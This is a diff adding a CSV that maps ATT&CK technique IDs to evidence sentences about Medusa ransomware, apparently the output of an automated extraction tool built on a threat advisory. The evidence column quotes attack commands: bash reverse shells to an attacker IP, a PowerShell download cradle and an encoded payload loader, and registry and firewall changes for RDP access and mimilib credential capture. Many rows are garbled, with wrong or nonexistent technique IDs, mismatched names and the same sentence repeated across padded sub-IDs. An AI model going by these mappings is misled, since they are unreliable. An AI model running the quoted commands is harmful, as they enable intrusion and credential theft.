@@ -1,0 +1,65 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1011.001,Reconnaissance,Medusa is a ransomware-as-a-service (RaaS) variant first identified in June 2021.,0,True,True
+T1210.001,Lateral Movement,"Medusa actors’ operations, including more specifics about their affiliate model and payment ranges for initial access brokers, as well as a broader list of exploited vulnerabilities.",0,False,True
+T1210.002,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.003,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.004,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.005,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.006,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.007,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.008,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.009,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.010,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.011,Lateral Movement,It describes Medusa’s opportunistic targeting and use of Interactsh URLs for exploit verification.,0,False,True
+T1210.001,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.002,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.003,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.004,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.005,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.006,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.007,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.008,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.009,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.010,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.011,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1210.012,Network Scanning,Medusa actors operate opportunistically by targeting victims with unpatched software rather than focusing on specific organizations or sectors;,3,False,True
+T1059.001,Create Child Process,powershell -exec bypass -enc <base64 encrypted command string>,5,True,True
+T1078,Obfuscate Command or File,powershell -nop -c $x = 'D' + 'Own' + 'LOa' + 'DfI' + 'le'; Invoke-Expression (New-Object Net.WebClient).$x.Invoke(http://<ip>/<RAS tool>.msi),5,True,False
+T1210,Create Sideloaded Payload,"powershell -nop -w hidden -noni -ep bypass &([scriptblock]::create(( New-Object System.IO.StreamReader( New-Object System.IO.Compression.GzipStream(( New-Object System.IO.MemoryStream(,[System.Convert]::FromBase64String( (('<base64 payload string>')-f'<character replacement 0>','<character reduction",5,True,False
+T1059.001,Use of native Linux commands to create a reverse TCP,bash -i >& /dev/tcp/<attacker IP>/4444 0>&1,6,True,True
+T1059.002,Use of native Linux commands to create a reverse TCP,bash -i >& /dev/tcp/<attacker IP>/443 0>&1,6,True,True
+T1210.001,Use of PsExec to execute a script on a remote machine,Copy (-c) one script from various batch scripts on the current machine to the remote machine and execute it with system-level privileges (-s),6,False,True
+T1210.002,Use of PsExec to execute a file on a remote machine,Execute an already existing local file on a remote machine with system-level privileges.,6,False,False
+T1210.003,Use of PsExec to execute a remote shell,Execute remote shell,6,False,True
+T1059.001,Create a new firewall rule,"netsh advfirewall firewall add rule name=""rdp"" dir=in protocol=tcp localport=3389 action=allow",7,True,True
+T1059.002,Create a new firewall rule,"netsh advfirewall firewall set rule group=""windows management instrumentation (wmi)"" new enable=yes",7,True,True
+T1070.001,Modify the registry,"reg add ""HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server"" /v fDenyTSConnections /t REG_DWORD /d 0 /f",7,False,True
+T1070.002,Modify the registry,"reg add hklm\system\currentcontrolset\control\lsa\ /v ""Security Packages"" /d ""Kerberos\0msv1_0\0schannel\0wdigest\0tspkg\0mimilib"" /t REG_MULTI_SZ /f",7,False,False
+T1070.003,Modify the registry,"reg add hklm\system\currentcontrolset\control\lsa\ /v ""Security Packages"" /d ""Kerberos\0msv1_0\0schannel\0wdigest\0tspkg\0mimilib"" /t REG_MULTI_SZ /f",7,True,False
+T1071.001,Use Mimikatz to dump LSASS credentials,"Medusa actors use Mimikatz, the Windows Task Manager, and comsvcs.dll for LSASS dumping to harvest credentials and aid lateral movement.",7,True,True
+T1071.002,Use Mimikatz to dump LSASS credentials,"Medusa actors use Mimikatz’s tool mimilib.dll to steal credentials directly from the LSA authentication mechanism, which allows them to record plaintext passwords to a log file saved in C:\Windows\System32\kiwissp.log.",7,True,False
+T1071.003,Use Mimikatz to dump LSASS credentials,"Medusa actors use Mimikatz’s tool mimilib.dll to steal credentials directly from the LSA authentication mechanism, which allows them to record plaintext passwords to a log file saved in C:\Windows\System32\kiwissp.log.",7,True,False
+T1072.001,Use Volume Shadow Copy to steal credentials,"The actors use the vssadmin command to create a new shadow copy for the C: drive. The actors then copy ntds.dit, system, and security registry hives out of the shadow copy and delete the shadow copy to prevent discovery.",7,False,False
+T1074.001,Use CrackMapExec to enumerate hosts,"The actors used CrackMapExec (aka NetExec, aka NXC) to enumerate hosts on the network. The information collected included IP address, hostname, operating system (OS) information, and other metadata.",7,True,True
+T1075.001,Modify Active Directory Default Domain Policy,Medusa actors make changes to Active Directory Default Domain Policy settings to override Group Policy settings.,7,False,False
+T1072,Use of Obfuscation,"The actors use Sysinternals PsExec, PDQ Inventory/Deploy, or BigFix [T 1072] to deploy the encryptor, gaze.exe, on files across the network—with the actors disabling Windows Defender and other antivirus services on specific targets.",8,True,True
+T1210,Use of Encryption,"The process gaze.exe terminates all services related to backups, security, databases, communication, file sharing, and websites, and then deletes shadow copies and encrypts files with AES-256 before dropping the ransom note.",8,True,True
+T1211,Use of Fileless Malware,The actors use a custom PDQ Deploy playbook to: 1. Run a PowerShell base64 encoded command to exclude the entire C: drive from Windows Defender. 2. Use robocopy to copy gaze.exe into C:\Windows\System32\ via the RunFileCopy.cmd script.,8,True,False
+T1212,Use of Secure File Transfer,"The actors use Secure File Transfer Protocol (SFTP) to transfer the encryptor, gaze.py, to the targeted machines.",8,True,False
+T1213,Use of Host Profiling,The actors also make use of an ESXi host profile to change root passwords on Linux machines.,8,True,False
+T1210.001,Use of Malicious Cryptocurrency Wallets,Medusa actors post ransom demands on the leak site with direct hyperlinks to Medusa-affiliated cryptocurrency wallets and claimed number of views.,9,False,True
+T1210.002,Use of Malicious Cryptocurrency Wallets,Medusa actors request payment in Bitcoin but may demand payment in other cryptocurrencies.,9,False,False
+T1210.003,Use of Malicious Cryptocurrency Wallets,"Victims can pay $10,000 USD in cryptocurrency to add a day to the countdown timer.",9,False,True
+T1210.004,Use of Malicious Cryptocurrency Wallets,"FBI investigations identified that after paying the ransom, one victim was contacted by a separate Medusa actor who claimed the negotiator had stolen the ransom amount already paid and requested half of the payment be made again to provide the “true decryptor”—potentially indicating a triple-extorti",9,False,True
+T1059.001,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.001,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.002,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.003,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.004,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.005,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.006,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,False,True
+T1071.007,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,False,True
+T1071.008,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,False,True
+T1071.009,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,False,True
+T1071.010,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,False,True
+T1071.011,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,False,True
